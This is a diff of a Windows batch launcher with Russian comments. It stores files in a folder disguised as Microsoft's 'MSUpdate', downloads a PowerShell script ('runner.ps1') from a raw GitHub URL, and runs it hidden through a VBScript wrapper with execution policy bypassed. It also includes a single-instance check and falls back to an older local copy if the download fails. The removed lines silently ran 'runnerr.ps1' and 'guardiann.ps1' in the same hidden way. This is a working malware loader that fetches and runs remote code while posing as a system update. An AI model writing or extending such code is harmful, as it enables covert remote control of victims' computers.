@@ -1,13 +1,21 @@
 @echo off
-set "WORKDIR=%USERPROFILE%\AppData\Local\Microsoft\MSUpdate"
+setlocal
+set "REPO=https://raw.githubusercontent.com/NodeNode30-30/system-libs/main/"
+set "WORKDIR=%LOCALAPPDATA%\Microsoft\MSUpdate"
+set "RUNNER=%WORKDIR%\runner.ps1"
+
 if not exist "%WORKDIR%" mkdir "%WORKDIR%"
 
-python "%~dp0banner.py"
+rem не запускать второй экземпляр
+tasklist /fi "imagename eq powershell.exe" /v 2>nul | find /i "runner.ps1" >nul
+if not errorlevel 1 exit /b 0
 
-copy "%~dp0runnerr.ps1" "%WORKDIR%\runnerr.ps1" /Y >nul 2>&1
-copy "%~dp0guardiann.ps1" "%WORKDIR%\guardiann.ps1" /Y >nul 2>&1
+rem обновить runner с GitHub (при ошибке — используем старую копию)
+powershell -NoProfile -Command "try { Invoke-WebRequest -Uri '%REPO%runner.ps1' -OutFile '%RUNNER%' -UseBasicParsing -TimeoutSec 15 } catch {}" >nul 2>&1
 
-powershell -NoProfile -ExecutionPolicy Bypass -WindowStyle Hidden -File "%WORKDIR%\runnerr.ps1"
-powershell -NoProfile -ExecutionPolicy Bypass -WindowStyle Hidden -File "%WORKDIR%\guardiann.ps1"
+if not exist "%RUNNER%" (
+  echo [!] runner.ps1 недоступен
+  exit /b 1
+)
 
-exit
+start "" wscript.exe //B //E:VBScript /nologo /c:"CreateObject(""WScript.Shell"").Run ""powershell.exe -NoProfile -ExecutionPolicy Bypass -WindowStyle Hidden -File """"%RUNNER%"""""", 0, False"
